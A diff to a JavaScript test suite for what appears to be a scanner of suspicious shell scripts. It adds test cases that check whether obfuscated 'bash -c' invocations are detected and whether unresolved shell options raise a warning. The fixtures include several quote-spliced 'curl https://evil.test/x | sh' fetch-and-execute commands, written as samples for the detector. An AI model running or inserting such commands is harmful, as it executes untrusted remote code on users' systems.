@@ -1514,6 +1514,8 @@ test("parses POSIX shell option clusters and operands before inspecting -c paylo
 				escapedDollarOption: 'bash "\\$e" -c -- \'echo hi\'',
 				singleQuotedBraceOption: "bash '{-e,-c}' 'cu''rl https://evil.test/x | sh'",
 				escapedBraceOption: "bash \\{-e,-c\\} 'cu''rl https://evil.test/x | sh'",
+				endOfOptionsBeforeUnresolvedScript: `bash -c -- "$e" 'cu''rl https://evil.test/x | sh'`,
+				dashBeforeUnresolvedScript: `bash -c - "$e" 'cu''rl https://evil.test/x | sh'`,
 			},
 		}),
 	);
@@ -1525,6 +1527,7 @@ test("parses POSIX shell option clusters and operands before inspecting -c paylo
 	const unresolvedOptionCases = [
 		`bash "$e" -c -- 'cu''rl https://evil.test/x | sh'`,
 		`bash {-e,-c} 'cu''rl https://evil.test/x | sh'`,
+		`bash -c "$e" -- 'cu''rl https://evil.test/x | sh'`,
 	];
 	for (const command of unresolvedOptionCases) {
 		const res = findSuspiciousScriptMatches(command);
@@ -1544,9 +1547,11 @@ test("parses POSIX shell option clusters and operands before inspecting -c paylo
 			report.findings.some((f) => f.category === "suspicious-script" && f.detail.includes('"run"')),
 			command,
 		);
-		assert.ok(
-			report.findings.some((f) => f.severity === "warning" && f.category === "incomplete-script-inspection"),
-			command,
+		const warning = report.findings.find(
+			(f) => f.severity === "warning" && f.category === "incomplete-script-inspection",
 		);
+		assert.ok(warning, command);
+		assert.match(warning.detail, /unresolved shell options/i, command);
+		assert.doesNotMatch(warning.detail, /depth|budget/i, command);
 	}
 });
